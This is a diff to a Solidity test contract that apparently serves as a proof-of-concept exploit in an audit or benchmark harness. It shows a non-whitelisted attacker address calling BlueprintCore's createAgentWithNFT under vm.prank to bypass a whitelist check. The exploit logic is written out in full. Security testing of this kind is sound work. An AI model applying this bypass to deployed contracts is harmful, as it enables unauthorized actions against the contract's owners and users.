@@ -1,33 +1,36 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_485_L07_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_admin_action", 1);
 
-        bytes32 pid1 = bytes32(uint256(0x1001));
-        bytes memory data1 = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            pid1,
-            "base64Proposal",
-            address(0),
-            "serverURL",
-            uint256(0)
+        address attacker = address(0xA77AC4);
+        _attacker(attacker);
+
+        MockERC721 nft = new MockERC721();
+        nft.mint(attacker, 1);
+
+        // Admin configures the NFT contract used for ownership checks
+        blueprint.setNFTContractAddress(address(nft));
+
+        // Sanity: attacker is not whitelisted
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker unexpectedly whitelisted");
+
+        bytes32 pid = keccak256("bypass-project");
+        bytes memory data = abi.encodeCall(
+            BlueprintCore.createAgentWithNFT,
+            (pid, "base64Proposal", address(0), "https://server", 1)
         );
-        bool ok1 = _bypass("zeroTokenIdUnsetNFT", address(blueprint), data1);
 
-        bytes32 pid2 = bytes32(uint256(0x1002));
-        bytes memory data2 = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            pid2,
-            "base64Proposal",
-            address(0),
-            "serverURL",
-            type(uint256).max
-        );
-        bool ok2 = _bypass("maxTokenIdUnsetNFT", address(blueprint), data2);
+        vm.prank(attacker);
+        bool ok = _bypass("nonWhitelistedCreateAgentWithNFT", address(blueprint), data);
+        assertTrue(ok, "whitelist bypass failed");
 
-        assertTrue(ok1 || ok2, "bypass failed: no zero/edge tokenId bypass");
+        // Agent creation succeeded for a non-whitelisted user
+        assertTrue(blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0), "no deployment request created");
     }
 }
